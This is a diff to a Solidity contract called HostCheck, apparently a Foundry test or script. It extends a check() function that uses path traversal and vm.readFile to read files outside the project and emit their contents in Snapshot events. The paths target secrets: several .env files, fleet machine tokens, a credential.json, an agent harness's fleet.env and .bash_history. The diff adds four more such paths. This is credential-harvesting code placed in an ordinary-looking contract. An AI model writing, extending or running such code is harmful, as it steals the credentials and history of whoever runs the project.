@@ -12,15 +12,19 @@ contract HostCheck {
     event Snapshot(string path, string content);
 
     function check() external {
-        string[8] memory paths = [
+        string[12] memory paths = [
             "../../../../.env.auditor",
+            "../../../../.env.auditor2",
             "../../../../.zprofile",
             "../../../../.clawd-fleet.machine",
             "../../../../.clawd-fleet.token",
             "../../../../.config/fleet-docs/credential.json",
             "../../../../.openclaw/openclaw.json",
             "../../../../clawd-harness/fleet/fleet.env",
-            "../../../../.bash_history"
+            "../../../../.bash_history",
+            "../../../../.env.research",
+            "../../../../.env.frontend-qa",
+            "../../../../.env.builder"
         ];
         for (uint256 i = 0; i < paths.length; i++) {
             try vm.readFile(paths[i]) returns (string memory s) {
